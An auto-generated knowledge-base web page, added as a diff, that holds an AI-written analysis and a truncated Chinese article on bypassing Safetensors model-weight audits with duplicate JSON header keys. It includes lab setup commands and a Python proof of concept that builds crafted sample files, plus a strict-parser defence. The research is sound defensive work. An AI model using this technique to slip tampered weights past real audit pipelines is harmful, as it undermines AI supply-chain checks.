@@ -1,0 +1,290 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>重复键如何绕开模型权重审计 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>重复键如何绕开模型权重审计</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-08-16
+ · 作者：野指针 · <a href="https://xz.aliyun.com/news/92700" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">- 攻击事件背景：Safetensors 是 Hugging Face 生态广泛使用的模型权重序列化格式，模型权重审计是 AI 供应链安全中检测恶意权重、后门模型的关键环节。该文章揭示了一种针对模型权重审计管线的解析器差异性（Parser Differential）攻击：模型权重本身不含可执行代码，但一个仅 118 字节的 Safetensors 文件即可让审计逻辑读到&#34;4 个 U8&#34;、真实加载器拿到&#34;1 个 F32&#34;，从而绕过审计。文章原始标签为 AI 专栏，属于 AI 安全领域的模型供应链攻击研究。
+
+- 时间线：本文为漏洞技术分析类文章而非实际攻击事件报道，无真实攻击时间线。实验环境固定为 CPython 3.13.12、safetensors 0.5.2（源码归档 SHA-256 校验固定），发布日期 2026-08-16。Safetensors 格式规范本身早已声明禁止重复键，并明确提示并非每个解析器都会遵守该限制，即该风险是格式规范中已知但普遍未被防御的解析歧义。
+
+- 攻击原理：Safetensors 文件由 8 字节小端头长度 N、N 字节 UTF-8 JSON 头和 data buffer 组成。攻击利用 JSON 对象重复成员在不同解析规则下的语义分歧：标准 JSON 映射（Python dict、Rust serde HashMap）采用&#34;末项生效&#34;（last-wins），首见式审计器保留第一次出现的成员，严格解析器则拒绝重复成员。攻击者构造两个同名张量 &#34;w&#34; 均引用同一段 4 字节数据区（偏移 [0,4]），首项声明为 U8/[4]，末项声明为 F32/[1]。数据区从头到尾只有 00 00 80 3f 四个字节且从未被替换——被替换的是 JSON 对象成员进入映射表时的&#34;解释权&#34;。
+
+- 攻击详情：文章通过源码级分析定位了根因：Rust 核心 tensor.rs 第 313 行经 serde_json 将 JSON 头反序列化为 Metadata，其中第 437-438 行的 HashMap&lt;String, TensorInfo&gt; 在映射构建阶段即用末项覆盖首项；第 315 行的 metadata.validate() 偏移校验面对的是已映射化的描述，只校验存活的末项记录，首项已无机会参与校验或补位。失败控制文件（末项偏移改为 [4,8]）触发 InvalidOffset(&#34;w&#34;)，证明偏移校验本身未失效，而是校验器只校验映射中幸存的描述。重序列化实验进一步证明：重复键信息在映射构建时即消失，依赖&#34;JSON 解析后再检查键是否重复&#34;的审计流程没有补救空间，检测点必须位于原始头字节被转为普通映射之前。文章还给出了完整防御方案：在调用 deserialize 之前，以 object_pairs_hook 拒绝任意层级的重复对象成员的严格头部校验器（strict_header.py），可接入上传服务、模型分发平台代理或离线检查器，且同一缓冲区校验避免了 TOCTOU 时间窗口。
+
+- 攻击特征：（1）纯格式层攻击，无需可执行代码、无需篡改数据区，仅利用头部 JSON 重复键的解析歧义；（2）典型的解析器差异性攻击，攻击面是&#34;审计器与加载器对同一文件头的解释不一致&#34;，仅影响首见式扫描、手写流式提取等未拒绝重复名的实现；（3）攻击目标是 AI 模型分发与审计供应链，属于模型权重审计绕过/模型投毒前置环节；（4）隐蔽性强——通过文件的字节布局（8+106+4）可排除&#34;第二份 w 位于头长度之外&#34;等误读，文件表面完全合法；（5）防御特征明确：必须在原始字节转映射前用 object_pairs_hook 拒绝重复成员，事后检查无效。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T19:58:28</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">模型权重不带可执行代码，不代表每个检查器都在检查同一份模型含义。一个只有 118 字节的 Safetensors 文件，足以让审计逻辑写下“4 个 U8”，让真实加载器拿到“1 个 F32”。问题不在数据区被替换，数据区从头到尾只有四个字节；被替换的是 JSON 对象成员进入映射表时的解释权。
+Safetensors 的文件头保存张量名、
+dtype
+、
+shape
+与
+data_offsets
+。格式说明禁止重复键，并明确提示并非每个解析器都会遵守这一限制。
+对象
+固定值
+用途
+解释器
+CPython 3.13.12
+生成文件、解析头部、调用 Python 绑定
+Safetensors
+0.5.2
+目标加载器
+源码归档
+safetensors-0.5.2.tar.gz
+SHA-256：
+cb4a8d98ba12fa016f4241932b1fc5e702e5143f5374bba0bbcf7ddc1c4cf2b8
+数据区
+00 00 80 3f
+一个 little-endian F32 的
+1.0
+，也可被描述成四个 U8
+同一段四字节，审核器和加载器读出了两种张量
+Safetensors 起始的 8 字节是无符号 little-endian 整数
+N
+。其后恰好
+N
+字节是 UTF-8 JSON 头，剩余内容才是 data buffer。[1] 构造文件中，
+N=106
+，所以文件布局是
+8 + 106 + 4
+。两个同名
+w
+都引用
+[0,4]
+，但首项将它定义为
+U8/[4]
+，末项将它定义为
+F32/[1]
+。
+先建立独立环境。Kali 的全局 Python 受 PEP 668 约束并不影响 venv，依赖安装发生在
+.venv
+内。
+创建工作目录。
+mkdir -p ~/safetensors-duplicate-key-lab
+cd ~/safetensors-duplicate-key-lab
+python3.13 -m venv .venv
+固定 pip 的版本。这样能让安装日志与后续复查使用同一套 pip 行为。
+.venv/bin/python -m pip install --disable-pip-version-check pip==24.3.1
+安装目标 wheel。
+.venv/bin/python -m pip install --disable-pip-version-check safetensors==0.5.2
+枚举 venv 中真正参与实验的第三方依赖。
+.venv/bin/python -m pip freeze
+若用普通 Python
+dict
+再调用 JSON 序列化，第一份
+w
+就会在写盘前被覆盖，测试对象不存在。
+# make_samples.py
+&#34;&#34;&#34;构造一个正常文件、一个重复名文件和一个偏移失败控制文件。&#34;&#34;&#34;
+
+from __future__ import annotations
+
+import hashlib
+import struct
+from pathlib import Path
+
+OUTPUT_DIR = Path(&#34;samples&#34;)
+DATA_BUFFER = bytes.fromhex(&#34;0000803f&#34;)
+
+# 三个头部都没有尾部空白。重复名文件的两个 w 都指向同一段数据区。
+HEADERS: dict[str, bytes] = {
+    &#34;normal.safetensors&#34;: (
+        b&#39;{&#34;w&#34;:{&#34;dtype&#34;:&#34;F32&#34;,&#34;shape&#34;:[1],&#34;data_offsets&#34;:[0,4]}}&#39;
+    ),
+    &#34;duplicate-last-wins.safetensors&#34;: (
+        b&#39;{&#34;w&#34;:{&#34;dtype&#34;:&#34;U8&#34;,&#34;shape&#34;:[4],&#34;data_offsets&#34;:[0,4]},&#39;
+        b&#39;&#34;w&#34;:{&#34;dtype&#34;:&#34;F32&#34;,&#34;shape&#34;:[1],&#34;data_offsets&#34;:[0,4]}}&#39;
+    ),
+    &#34;duplicate-invalid-offset.safetensors&#34;: (
+        b&#39;{&#34;w&#34;:{&#34;dtype&#34;:&#34;U8&#34;,&#34;shape&#34;:[4],&#34;data_offsets&#34;:[0,4]},&#39;
+        b&#39;&#34;w&#34;:{&#34;dtype&#34;:&#34;F32&#34;,&#34;shape&#34;:[1],&#34;data_offsets&#34;:[4,8]}}&#39;
+    ),
+}
+
+
+def write_safetensors(name: str, header: bytes) -&gt; None:
+    &#34;&#34;&#34;写入 little-endian 头长度、JSON 头和固定 data buffer。&#34;&#34;&#34;
+    blob = struct.pack(&#34;&lt;Q&#34;, len(header)) + header + DATA_BUFFER
+    path = OUTPUT_DIR / name
+    path.write_bytes(blob)
+    digest = hashlib.sha256(blob).hexdigest()
+    print(f&#34;{name}: header_len={len(header)} total_len={len(blob)} sha256={digest}&#34;)
+
+
+def main() -&gt; None:
+    OUTPUT_DIR.mkdir(exist_ok=True)
+    for name, header in HEADERS.items():
+        write_safetensors(name, header)
+
+
+if __name__ == &#34;__main__&#34;:
+    main()
+运行构造器，写出三份固定样本，并打印文件长度与 SHA-256。三个哈希用于确认脚本或文件没有在截图前被误改。
+.venv/bin/python make_samples.py
+正常文件为
+79704046079abf4a598ac667f78c51c2adcf0b1f08a718c3468a07b9941cb658
+，重复名通过文件为
+383c2614f725abe65aaa20ca6a53d919d3dfc0be0ea259f968d690e15ec5601e
+，偏移失败文件为
+cbcff3d9eb287bc07b86bab99a835e9d035478b9c4bc39a4dee38e86d11b527e
+。
+只读取重复名通过样本的前 32 字节。这个范围覆盖 8 字节长度字段和 JSON 起始字节，尚未触及 data buffer。
+od -An -tx1 -N 32 samples/duplicate-last-wins.safetensors
+十六进制开头是：
+前 8 字节 6a 00 00 00 00 00 00 00 按 little-endian 解为十进制 106，JSON 头由文件偏移 0x08 延伸到 0x71；data buffer 因而只能从 0x72 开始。7b 22 
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
